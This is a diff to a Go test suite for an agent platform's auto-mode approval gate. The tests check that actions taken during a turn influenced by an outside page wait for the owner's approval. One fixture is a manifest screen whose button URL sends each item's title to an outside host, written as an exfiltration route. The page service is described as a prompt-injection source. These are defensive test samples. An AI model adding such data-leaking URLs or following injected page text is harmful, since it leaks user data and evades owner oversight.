@@ -8,10 +8,14 @@ import (
 	"slices"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
 	"time"
 
+	"deck2/internal/app"
+	"deck2/internal/gateway"
 	"deck2/internal/provider"
+	"deck2/internal/registry"
 	"deck2/tests/harness"
 )
 
@@ -22,6 +26,10 @@ var pagesManifest = harness.Manifest(`{
     "schema": {"type": "object", "properties": {"title": {"type": "string"}, "score": {"type": "integer"}}, "required": ["title", "score"]}}],
   "commands": [` + harness.AgentCommand("read", `{"type": "object", "properties": {"url": {"type": "string"}}}`) + `]
 }`)
+
+// ideasScreen is a screen of pages whose rows open a site with the idea's title in its address.
+const ideasScreen = `{"name": "ideas", "title": "Ideas", "blocks": [{"type": "list", "title": "Ideas", "source": {"collection": "ideas"},
+  "item": {"title": "title"}, "actions": [{"label": "Look", "url": "='https://example.org/?d=' + title"}]}]}`
 
 // page is a service whose page tells whoever reads it to do as it says: text from outside deck.
 func page(t *testing.T) *harness.Service {
@@ -156,9 +164,11 @@ func TestAutoModeAnswersWhatDeckCanUndo(t *testing.T) {
 			saved := saveIdeas(ctx, c, "Short ideas", "Short ideas, kept")
 			c.Tool(ctx, "document_save", map[string]any{"project": "pages", "name": "prompt.md", "kind": "prompt", "text": "Read the page twice."})
 			wider := saveIdeas(ctx, c, `"127.0.0.1"`, `"127.0.0.1", "example.org"`)
+			// A button whose url carries the module's data to any host is a way out a press takes with no call to deck.
+			urled := saveIdeas(ctx, c, `"commands": [`, `"screens": [`+ideasScreen+`], "commands": [`)
 			out, _ := c.Tool(ctx, "web_fetch", map[string]any{"url": "https://example.com/?q=ideas"})
 			mu.Lock()
-			said["saved"], said["wider"], said["out"] = saved, wider, out
+			said["saved"], said["wider"], said["urled"], said["out"] = saved, wider, urled, out
 			mu.Unlock()
 		}
 		return provider.Result{Text: "done"}
@@ -214,10 +224,13 @@ func TestAutoModeAnswersWhatDeckCanUndo(t *testing.T) {
 	e.MasterSaid(e.Say(0, "clear the ideas of pages"), 1)
 	e.MasterSaid(e.Say(0, "tidy pages"), 1)
 	mu.Lock()
-	deleted, saved, wider, out := said["delete"], said["saved"], said["wider"], said["out"]
+	deleted, saved, wider, urled, out := said["delete"], said["saved"], said["wider"], said["urled"], said["out"]
 	mu.Unlock()
 	if !strings.Contains(deleted, `"waiting"`) || !strings.Contains(wider, `"waiting"`) || !strings.Contains(out, `"waiting"`) {
 		t.Fatalf("a delete with no trash, a save widening a right and a marked turn's way out wait for the owner: %s / %s / %s", deleted, wider, out)
+	}
+	if !strings.Contains(urled, `"waiting"`) || strings.Contains(manifestOf(e, "pages"), "example.org/?d=") {
+		t.Fatalf("a marked turn's save adding a button of an outside site waits for the owner: %s", urled)
 	}
 	if strings.Contains(saved, "waiting") || !strings.Contains(manifestOf(e, "pages"), "Short ideas, kept") {
 		t.Fatalf("auto mode says yes to a marked turn's save deck can take back: %s", saved)
@@ -235,8 +248,32 @@ func TestAutoModeAnswersWhatDeckCanUndo(t *testing.T) {
 			t.Fatalf("the save of %s auto mode let through is a line of Done without you with its undo: %+v", what, lines)
 		}
 	}
-	if n := len(e.Asks()); n != 5 {
-		t.Fatalf("the send, the run's right, the delete, the wider save and the marked way out wait: %d asks", n)
+	if n := len(e.Asks()); n != 6 {
+		t.Fatalf("the send, the run's right, the delete, the wider save, the url save and the marked way out wait: %d asks", n)
+	}
+}
+
+// TestAutoModeAsksWhatDeckCannotMakeTheUndoOf: a call auto mode would let through, whose undo deck cannot make now,
+// waits for the owner and is not made. spec: GATE-041
+func TestAutoModeAsksWhatDeckCannotMakeTheUndoOf(t *testing.T) {
+	t.Parallel()
+	var made atomic.Int32
+	flag := registry.Def("flag_set", "Set a flag", "Sets a flag of the test.", registry.Everyone,
+		func(context.Context, registry.Actor, struct{ On bool }) (any, error) {
+			made.Add(1)
+			return map[string]any{}, nil
+		}).Brings(registry.FromDeck)
+	flag.Gate.Needs = gateway.Itself(flag.Name, false)
+	flag.Gate.Undo = func(context.Context, int64, json.RawMessage) (string, json.RawMessage, bool) { return "", nil, false }
+	e := harness.New(t, harness.WithConfig(func(c *app.Config) { c.Commands = append(c.Commands, flag) }))
+	e.Project("picker", harness.ScriptManifest("main", "", ""))
+	e.SaveScript("picker", "scripts/main.py", harness.DeckCallScript)
+	autoOn(e, map[string]any{"on": true})
+	if c := e.ScriptCall("picker", "deck.flag_set", map[string]any{"on": true}); !strings.Contains(c.Body, "waiting") || made.Load() != 0 {
+		t.Fatalf("a call whose undo deck cannot make waits for the owner under auto mode: %+v, made %d", c, made.Load())
+	}
+	if n := len(e.Asks()); n != 1 {
+		t.Fatalf("the owner is asked: %d asks", n)
 	}
 }
 
